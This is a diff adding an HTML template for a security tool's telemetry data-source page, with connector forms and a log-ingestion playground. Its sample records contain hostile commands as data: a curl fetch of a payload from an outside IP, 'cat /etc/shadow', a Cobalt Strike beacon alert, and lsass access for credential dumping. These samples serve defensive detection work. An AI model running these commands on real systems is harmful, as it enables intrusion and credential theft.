@@ -1,0 +1,121 @@
+{% extends "base.html" %}
+{% block title %}Data Sources — AEGIS{% endblock %}
+{% block page_title %}Telemetry Data Sources &amp; Normalization Adapters{% endblock %}
+
+{% block content %}
+<div class="card">
+  <div class="card-header">
+    <div class="card-title">🔌 Configured Telemetry Connectors ({{ sources|length }})</div>
+  </div>
+  <table class="data-table">
+    <thead><tr><th>Connector</th><th>Adapter Type</th><th>Endpoint / Index</th><th>Status</th><th>Last Sync</th></tr></thead>
+    <tbody>
+      {% for s in sources %}
+        <tr>
+          <td><strong>{{ s.name }}</strong></td>
+          <td class="mono">{{ s.source_type }}</td>
+          <td class="mono" style="font-size:0.74rem;">{{ s.endpoint }} ({{ s.index_pattern }})</td>
+          <td><span class="badge {% if s.status == 'healthy' %}badge-resolved{% elif s.status == 'error' %}badge-critical{% else %}badge-low{% endif %}">{{ s.status }}</span></td>
+          <td class="mono" style="font-size:0.72rem;">{{ s.last_sync_at[:19] if s.last_sync_at else 'Standby' }}</td>
+        </tr>
+      {% endfor %}
+    </tbody>
+  </table>
+</div>
+
+<div class="grid-2">
+  <div class="card">
+    <div class="card-header">
+      <div class="card-title">⚗ Live Multi-Source Adapter Ingestion Playground</div>
+    </div>
+    <form onsubmit="event.preventDefault(); ingestAdapted();">
+      <label style="display:block;font-size:0.76rem;color:var(--text-muted);margin-bottom:4px;">Telemetry Adapter</label>
+      <select id="ingest-adapter" onchange="loadSampleAdapter(this.value)" style="margin-bottom:10px;">
+        <option value="linux_auditd">Linux Auditd (EXECVE / SYSCALL / USER_AUTH)</option>
+        <option value="zeek">Zeek Network Logs (conn.log / dns.log)</option>
+        <option value="suricata">Suricata IDS (eve.json alerts)</option>
+        <option value="windows_event_log">Windows Event Log / Sysmon EVTX</option>
+      </select>
+      <label style="display:block;font-size:0.76rem;color:var(--text-muted);margin-bottom:4px;">Raw Telemetry JSON Array</label>
+      <textarea id="ingest-json" rows="9" class="mono" style="font-size:0.74rem;margin-bottom:10px;"></textarea>
+      <button type="submit" class="btn btn-primary">Normalize &amp; Correlate into CaseStore →</button>
+      <div id="ingest-msg" style="margin-top:8px;font-size:0.78rem;"></div>
+    </form>
+  </div>
+
+  <div class="card">
+    <div class="card-header">
+      <div class="card-title">⚙ Register / Update SIEM Connector</div>
+    </div>
+    <form onsubmit="event.preventDefault(); saveSource();">
+      <label style="display:block;font-size:0.74rem;color:var(--text-muted);margin-bottom:4px;">Connector Name</label>
+      <input type="text" id="src-name" placeholder="Prod OpenSearch Security Index" required style="margin-bottom:8px;">
+      <label style="display:block;font-size:0.74rem;color:var(--text-muted);margin-bottom:4px;">Type</label>
+      <select id="src-type" style="margin-bottom:8px;">
+        <option value="elasticsearch">Elasticsearch / OpenSearch</option>
+        <option value="windows_event_log">Windows Event Logs</option>
+        <option value="linux_auditd">Linux Auditd</option>
+        <option value="zeek">Zeek Sensor</option>
+        <option value="suricata">Suricata EVE</option>
+      </select>
+      <label style="display:block;font-size:0.74rem;color:var(--text-muted);margin-bottom:4px;">HTTPS Endpoint / URI</label>
+      <input type="url" id="src-endpoint" placeholder="https://siem.example.org:9200" required style="margin-bottom:8px;">
+      <label style="display:block;font-size:0.74rem;color:var(--text-muted);margin-bottom:4px;">Index Pattern</label>
+      <input type="text" id="src-index" value="winlogbeat-*" style="margin-bottom:10px;">
+      <button type="submit" class="btn btn-secondary">Save Data Source Configuration</button>
+      <div id="src-msg" style="margin-top:8px;font-size:0.78rem;"></div>
+    </form>
+  </div>
+</div>
+{% endblock %}
+
+{% block scripts %}
+<script>
+  const SAMPLES = {
+    linux_auditd: [
+      { type: "EXECVE", timestamp: "2026-12-01T10:00:00Z", hostname: "linux-app-01", username: "deploy", exe: "/usr/bin/curl", proctitle: "curl -s http://198.51.100.42/payload.sh -o /tmp/p.sh", pid: 4012, ppid: 4010 },
+      { type: "SYSCALL", timestamp: "2026-12-01T10:00:12Z", hostname: "linux-app-01", username: "deploy", exe: "/bin/cat", proctitle: "cat /etc/shadow", pid: 4015, ppid: 4012 }
+    ],
+    zeek: [
+      { ts: "2026-12-01T10:01:00Z", uid: "Czk1001", hostname: "zeek-core", "id.orig_h": "10.0.1.15", "id.resp_h": "10.0.1.50", "id.resp_p": 445, proto: "smb" },
+      { ts: "2026-12-01T10:01:15Z", uid: "Czk1002", hostname: "zeek-core", "id.orig_h": "10.0.1.15", "id.resp_h": "198.51.100.42", "id.resp_p": 443, proto: "ssl" }
+    ],
+    suricata: [
+      { timestamp: "2026-12-01T10:02:00Z", host: "ids-edge-01", src_ip: "10.0.1.15", dest_ip: "198.51.100.42", dest_port: 443, flow_id: 991827, alert: { signature_id: 2029001, signature: "ET MALWARE Cobalt Strike HTTPS Beacon", category: "A Network Trojan was detected", severity: 1 } }
+    ],
+    windows_event_log: [
+      { source_record_id: "win-1", timestamp: "2026-12-01T10:05:00Z", Computer: "LAB-WS05", Channel: "Microsoft-Windows-Sysmon/Operational", EventID: 10, SourceImage: "C:\\Tools\\dump.exe", TargetImage: "C:\\Windows\\System32\\lsass.exe", GrantedAccess: "0x1010", SourceProcessGuid: "{aaaa-1111}" }
+    ]
+  };
+  function loadSampleAdapter(kind) {
+    document.getElementById('ingest-json').value = JSON.stringify(SAMPLES[kind] || [], null, 2);
+  }
+  async function ingestAdapted() {
+    const msg = document.getElementById('ingest-msg');
+    let recs;
+    try { recs = JSON.parse(document.getElementById('ingest-json').value); } catch (e) { msg.textContent = 'Invalid JSON'; return; }
+    const resp = await fetch('/api/v1/integrations/ingest', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ source_type: document.getElementById('ingest-adapter').value, records: recs })
+    });
+    const d = await resp.json();
+    msg.style.color = resp.ok ? 'var(--accent-emerald)' : 'var(--accent-rose)';
+    msg.textContent = resp.ok ? `✔ Ingested & correlated into ${d.incidents.length} incident(s) (Run ${d.run_id.slice(0,10)})` : ('✖ ' + d.error);
+  }
+  async function saveSource() {
+    const resp = await fetch('/api/v1/integrations/sources', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        name: document.getElementById('src-name').value,
+        source_type: document.getElementById('src-type').value,
+        endpoint: document.getElementById('src-endpoint').value,
+        index_pattern: document.getElementById('src-index').value
+      })
+    });
+    const msg = document.getElementById('src-msg');
+    msg.style.color = resp.ok ? 'var(--accent-emerald)' : 'var(--accent-rose)';
+    msg.textContent = resp.ok ? '✔ Connector saved. Reload to view updated table.' : '✖ Failed to save';
+  }
+  window.addEventListener('DOMContentLoaded', () => loadSampleAdapter('linux_auditd'));
+</script>
+{% endblock %}
